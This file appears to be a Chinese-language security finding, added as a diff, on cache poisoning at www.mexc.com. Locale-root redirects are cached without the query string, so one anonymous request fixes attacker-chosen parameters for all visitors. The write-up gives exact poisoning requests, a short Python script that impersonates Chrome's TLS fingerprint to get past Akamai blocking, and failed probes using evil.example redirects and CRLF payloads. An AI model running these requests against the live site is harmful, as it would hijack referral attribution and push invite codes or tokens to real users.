@@ -1,0 +1,145 @@
+# MEXC www.mexc.com 语言根路径重定向缓存投毒
+
+## 结论
+
+www.mexc.com 的 Akamai 边缘对语言根路径（`/en-US` `/vi-VN` `/pt-BR` `/ja-JP` `/ko-KR` `/ru-RU` `/zh-CN`）的 301/308 重定向**按路径缓存，query string 不进缓存键**。源站虽然返回 `Cache-Control: max-age=0,must-revalidate`，边缘仍然缓存该重定向。
+
+后果：任意匿名者的一发请求即可把 query 固化到该语言入口的落地 URL，之后所有访客——包括带完全不同 query、甚至完全不带 query 的——都会被 308 到验证者指定的 URL。
+
+## 前置条件
+
+1. 零账号、零 Cookie，匿名即可。
+2. **必须有 Chrome TLS 指纹**：Akamai 对裸 curl / python-requests 返回 403，用 `curl_cffi impersonate=chrome131` 即可通过。这是本目标最常见的假阴性来源。
+3. 验证者与受害者需命中同一 Akamai POP（缓存是边缘级、TTL 短）。有系统/记录代理时先确认出口落在哪个 POP。
+4. 全程串行 GET，不要并发轰炸边缘。
+
+## 复现：三发定论（以 /vi-VN 为例）
+
+P 为唯一标记串，例如 `ARTV-1s1hckbq`。
+
+### ① 写缓存（这一发必须 Miss）
+
+```http
+GET /vi-VN?utm_source=ARTV-1s1hckbq HTTP/1.1
+Host: www.mexc.com
+User-Agent: <Chrome UA>
+```
+
+```http
+HTTP/1.1 308
+location: /vi-VN/?utm_source=ARTV-1s1hckbq
+x-cache: Miss from child, Miss from parent
+cache-control: max-age=0,must-revalidate
+```
+
+注意：源站明说 `max-age=0,must-revalidate`，边缘仍然缓存了这个 308。
+
+### ② 受害者带完全不同的 query
+
+```http
+GET /vi-VN?utm_source=twitter&utm_medium=social HTTP/1.1
+Host: www.mexc.com
+User-Agent: <Chrome UA>
+```
+
+```http
+HTTP/1.1 308
+location: /vi-VN/?utm_source=ARTV-1s1hckbq     <-- 仍是①的值
+server-timing: cdn-cache; desc=HIT, edge; dur=1
+x-cache: Redirect from child
+```
+
+### ③ 完全不带 query 的正常访客
+
+```http
+GET /vi-VN HTTP/1.1
+Host: www.mexc.com
+User-Agent: <Chrome UA>
+```
+
+```http
+HTTP/1.1 308
+location: /vi-VN/?utm_source=ARTV-1s1hckbq
+x-cache: Redirect from child
+```
+
+证明影响面覆盖所有访问该语言入口的用户，且不需要受害者做任何特殊操作。
+
+## 各 locale 的重定向形态（实测）
+
+| 入口 | 状态码 | Location |
+|---|---|---|
+| `/vi-VN` `/ja-JP` `/ko-KR` `/ru-RU` `/pt-BR` | 308 | `/<locale>/?utm_source=<P>` |
+| `/en-US` | 301 | `https://www.mexc.com/?utm_source=<P>` |
+| `/zh-CN` | 301 | `/zh-MY?utm_source=<P>` |
+
+所有 locale 上，受害者换 query / 不带 query 的请求都拿到验证者的 P。
+
+## 同一缓存键缺陷：首页 query 固化
+
+```http
+GET /?token=ARTCONTlxdpjxfzo HTTP/1.1
+Host: www.mexc.com
+```
+
+```http
+HTTP/1.1 200
+x-cache: Miss from child, Miss from parent
+```
+
+HTML 内 Next.js RSC flight 数据里出现 `"q":"?token=ARTCONTlxdpjxfzo"`。
+
+随后多次 `GET /`（plain）与 `/?ref=...` 均返回同一缓存页（`x-cache: Hit from child`），该 token 在页面中出现 2 次。
+
+用途：把任意参数（`token` / `inviteCode` / `utm_*` / `ref`）写进所有访客的落地页 RSC payload —— 推广归因可被单点劫持、邀请码可被批量投递。
+
+## 最小脚本
+
+```python
+from curl_cffi import requests as R
+import random
+
+s = R.Session(impersonate="chrome131")
+P = "ARTV-%08x" % random.getrandbits(32)
+
+r1 = s.get(f"https://www.mexc.com/vi-VN?utm_source={P}", allow_redirects=False)
+print(r1.status_code, r1.headers.get("location"), r1.headers.get("x-cache"))
+
+r2 = s.get("https://www.mexc.com/vi-VN?utm_source=twitter", allow_redirects=False)
+print(r2.status_code, r2.headers.get("location"), r2.headers.get("x-cache"),
+      r2.headers.get("server-timing"))
+# 判据：r2 的 location 里是 P，x-cache 含 "Redirect from child"
+```
+
+## 成立判据
+
+三发全中才算成立：
+
+1. 首发 Miss，Location 回显自己的 P；
+2. 换 query 后 `x-cache: Redirect from child`（或 `server-timing: cdn-cache; desc=HIT`），且 Location 里是第①发的 P，不是本次请求的 query；
+3. 不带 query 的请求同样被重定向到带 P 的 URL。
+
+只反射不缓存 = 只能记普通重定向，不构成本条。
+
+## 阴性对照与边界（已证否，别重复投入）
+
+- **外跳第三方域**：`/en-US//evil.example`、`/en-US/https:/evil.example` 均被归一化到 `https://www.mexc.com/` 同主机，未实现跨站跳转。
+- **CRLF 注入 Location**：query 里带 `%0d%0a` → Akamai 403。
+- **开放重定向链式参数**：`next=https://evil.example` → Akamai 403。
+- **XSS**：值在 RSC JSON 中被转义，含尖括号的 payload 直接被 Akamai 403，未达成脚本执行。
+
+因此危害面是「全体访客落地 URL 的 query 被单点固定」，不是外跳也不是 XSS，定级 medium。
+
+## 失败时的常见原因
+
+1. 用裸 curl / requests → Akamai 403（最常见假阴性），必须 curl_cffi chrome131。
+2. 第一发就是 HIT（缓存未过期）→ 换一个 locale 或等 TTL 再打。
+3. 验证者与受害者落在不同 POP → 各自独立缓存，看不到别人写的值。
+4. 并发请求互相覆盖 → 读到自己刚写的值，误判。
+5. 只看 301/308 状态码、不看 Location 与 x-cache → 把普通语言跳转误判为投毒。
+
+## 证据
+
+- `ev_vivn_poison.txt` / `ev_vivn_victim.txt` / `ev_vivn_victim_noquery.txt`（/vi-VN 三发）
+- `ev_ptbr_*.txt`（其他 locale）
+- `probe12.log`、`probe13.log`、`probe16.log`（首页 query 缓存）、`probe18.log`（阴性对照）
